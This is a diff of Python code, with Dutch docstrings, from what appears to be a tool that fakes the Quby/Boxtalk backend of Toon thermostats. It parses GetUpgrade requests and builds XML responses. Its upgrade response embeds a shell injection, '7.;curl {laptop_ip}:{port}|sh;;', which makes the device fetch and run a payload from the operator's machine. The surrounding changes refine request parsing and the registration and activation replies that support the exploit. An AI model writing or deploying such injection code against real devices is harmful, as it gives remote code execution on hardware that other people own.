@@ -50,36 +50,70 @@ def make_token_body(now: int | None = None) -> str:
 
 def parse_boxtalk_xml(body: str) -> tuple[str, str, str]:
     """Extraheer (commonname, requestid, action_name) uit een Boxtalk/Quby XML-bericht."""
-    commonname = ""
-    requestid = "1"
-    action_name = "unknown"
+    details = parse_get_upgrade_details(body)
+    return details["commonname"], details["requestid"], details["action"]
 
+
+def parse_get_upgrade_details(body: str) -> dict[str, str]:
+    """Extraheer Boxtalk-metadata en GetUpgrade-velden (arch, flav, ver, uuid, commonname, requestid)."""
+    info = {
+        "commonname": "",
+        "uuid": "",
+        "requestid": "1",
+        "action": "unknown",
+        "arch": "",
+        "flav": "",
+        "ver": "",
+    }
     if not body or not body.strip():
-        return commonname, requestid, action_name
+        return info
 
     try:
         root = ET.fromstring(body)
-        commonname = root.attrib.get("commonname") or root.attrib.get("destcommonname") or ""
-        requestid = root.attrib.get("requestid") or "1"
+        uuid = root.attrib.get("uuid") or ""
+        cn = root.attrib.get("commonname") or root.attrib.get("destcommonname") or ""
+        if not cn and ":" in uuid:
+            cn = uuid.split(":", 1)[0]
+        rid = root.attrib.get("requestid") or root.attrib.get("requestId") or ""
+        info["uuid"] = uuid
+        info["commonname"] = cn
         for child in root:
-            tag = child.tag
-            if "}" in tag:
-                tag = tag.split("}", 1)[1]
-            if tag:
-                action_name = tag
-                break
-        return commonname, requestid, action_name
+            tag = child.tag.split("}", 1)[1] if "}" in child.tag else child.tag
+            if tag and info["action"] == "unknown":
+                info["action"] = tag
+            for sub in child:
+                sub_tag = (sub.tag.split("}", 1)[1] if "}" in sub.tag else sub.tag).lower()
+                text = (sub.text or "").strip()
+                if sub_tag == "arch":
+                    info["arch"] = text
+                elif sub_tag == "flav":
+                    info["flav"] = text
+                elif sub_tag == "ver":
+                    info["ver"] = text
+                elif sub_tag == "requestid" and not rid and text:
+                    rid = text
+        info["requestid"] = rid or "1"
+        return info
     except ET.ParseError:
-        m_cn = re.search(r'commonname="([^"]*)"', body)
-        m_rid = re.search(r'requestid="([^"]*)"', body)
+        m_uuid = re.search(r'uuid="([^"]*)"', body)
+        m_cn = re.search(r'(?:commonname|destcommonname)="([^"]*)"', body)
+        m_rid = re.search(r'request[Ii]d="([^"]*)"', body)
         m_act = re.search(r"<(?:\w+:)?(\w+)", body.split(">", 1)[1] if ">" in body else body)
+        if m_uuid:
+            info["uuid"] = m_uuid.group(1)
         if m_cn:
-            commonname = m_cn.group(1)
+            info["commonname"] = m_cn.group(1)
+        elif ":" in info["uuid"]:
+            info["commonname"] = info["uuid"].split(":", 1)[0]
         if m_rid and m_rid.group(1):
-            requestid = m_rid.group(1)
+            info["requestid"] = m_rid.group(1)
         if m_act:
-            action_name = m_act.group(1)
-        return commonname, requestid, action_name
+            info["action"] = m_act.group(1)
+        for key in ("Arch", "Flav", "Ver"):
+            m_tag = re.search(rf"<{key}>([^<]*)</{key}>", body, re.IGNORECASE)
+            if m_tag:
+                info[key.lower()] = m_tag.group(1).strip()
+        return info
 
 
 def make_check_firmware(cn: str) -> str:
@@ -97,13 +131,18 @@ def make_check_firmware(cn: str) -> str:
     )
 
 
-def make_upgrade_response(cn: str, requestid: str, laptop_ip: str, payload_port: int) -> str:
-    """Bouw GetUpgradeResponse XML met shell-injectie naar de lokale payload-server."""
+def make_upgrade_response(
+    cn: str,
+    requestid: str,
+    laptop_ip: str,
+    payload_port: int,
+    dest_uuid: str | None = None,
+) -> str:
+    """Bouw GetUpgradeResponse XML met korte shell-injectie naar de lokale payload-server."""
     dest_cn = _xml_attr(cn or "unknown")
-    uuid = _xml_attr(f"{cn}:hcb_config" if cn else "unknown:hcb_config")
+    uuid = _xml_attr(dest_uuid or (f"{cn}:hcb_config" if cn else "unknown:hcb_config"))
     rid = _xml_attr(requestid or "1")
-    payload_url = f"http://{laptop_ip}:{int(payload_port)}/payload.sh"
-    inject = _xml_attr(f"7.;curl -s {payload_url}|sh;;")
+    inject = _xml_attr(f"7.;curl {laptop_ip}:{int(payload_port)}|sh;;")
     return (
         f'<action xmlns:u="http://schema.homeautomationeurope.com/quby" class="response" '
         f'uuid="0429a450-bd0c-11e0-962b-0800200c9a66" destuuid="{uuid}" '
@@ -119,10 +158,10 @@ def make_upgrade_response(cn: str, requestid: str, laptop_ip: str, payload_port:
     )
 
 
-def make_activation_info_response(cn: str, requestid: str) -> str:
+def make_activation_info_response(cn: str, requestid: str, dest_uuid: str | None = None) -> str:
     """Bouw getInformationForActivationCodeResponse XML."""
     dest_cn = _xml_attr(cn or "unknown")
-    uuid = _xml_attr(f"{cn}:happ_scsync" if cn else "unknown:happ_scsync")
+    uuid = _xml_attr(dest_uuid or (f"{cn}:happ_scsync" if cn else "unknown:happ_scsync"))
     rid = _xml_attr(requestid or "1")
     return (
         f'<action xmlns:u="http://schema.homeautomationeurope.com/quby" class="response" '
@@ -136,10 +175,10 @@ def make_activation_info_response(cn: str, requestid: str) -> str:
     )
 
 
-def make_register_response(cn: str, requestid: str) -> str:
-    """Bouw RegisterQubyResponse XML."""
+def make_register_response(cn: str, requestid: str, dest_uuid: str | None = None) -> str:
+    """Bouw RegisterQubyResponse XML (compatibel met zowel 4.x recovery als nieuwere firmware)."""
     dest_cn = _xml_attr(cn or "unknown")
-    uuid = _xml_attr(f"{cn}:happ_scsync" if cn else "unknown:happ_scsync")
+    uuid = _xml_attr(dest_uuid or (f"{cn}:happ_scsync" if cn else "unknown:happ_scsync"))
     rid = _xml_attr(requestid or "1")
     return (
         f'<action xmlns:u="http://schema.homeautomationeurope.com/quby" class="response" '
@@ -151,17 +190,16 @@ def make_register_response(cn: str, requestid: str) -> str:
         f'    <Status>IN_SUPPLY</Status>\n'
         f'    <ProductVariant>Toon</ProductVariant>\n'
         f'    <SoftwareUpdates>true</SoftwareUpdates>\n'
-        f'    <Rights>\n'
-        f'      <ElectricityDisplay>true</ElectricityDisplay>\n'
-        f'      <GasDisplay>false</GasDisplay>\n'
-        f'      <HeatDisplay>false</HeatDisplay>\n'
-        f'      <SmartHeatDisplayBasic>false</SmartHeatDisplayBasic>\n'
-        f'      <SmartHeatDisplayFull>false</SmartHeatDisplayFull>\n'
-        f'      <ProduDisplay>false</ProduDisplay>\n'
-        f'      <ElectricityOtherProvider>false</ElectricityOtherProvider>\n'
-        f'      <GasOtherProvider>false</GasOtherProvider>\n'
-        f'      <HeatWinner>false</HeatWinner>\n'
-        f'    </Rights>\n'
+        f'    <ElectricityDisplay>false</ElectricityDisplay>\n'
+        f'    <GasDisplay>false</GasDisplay>\n'
+        f'    <HeatDisplay>false</HeatDisplay>\n'
+        f'    <ProduDisplay>false</ProduDisplay>\n'
+        f'    <ContentApps>false</ContentApps>\n'
+        f'    <TelmiEnabled>false</TelmiEnabled>\n'
+        f'    <HeatWinner>false</HeatWinner>\n'
+        f'    <ElectricityOtherProvider>false</ElectricityOtherProvider>\n'
+        f'    <GasOtherProvider>false</GasOtherProvider>\n'
+        f'    <DistrictHeatOtherProvider>false</DistrictHeatOtherProvider>\n'
         f'    <CustomerName>TSC</CustomerName>\n'
         f'    <Success>true</Success>\n'
         f'    <Reason>Success</Reason>\n'
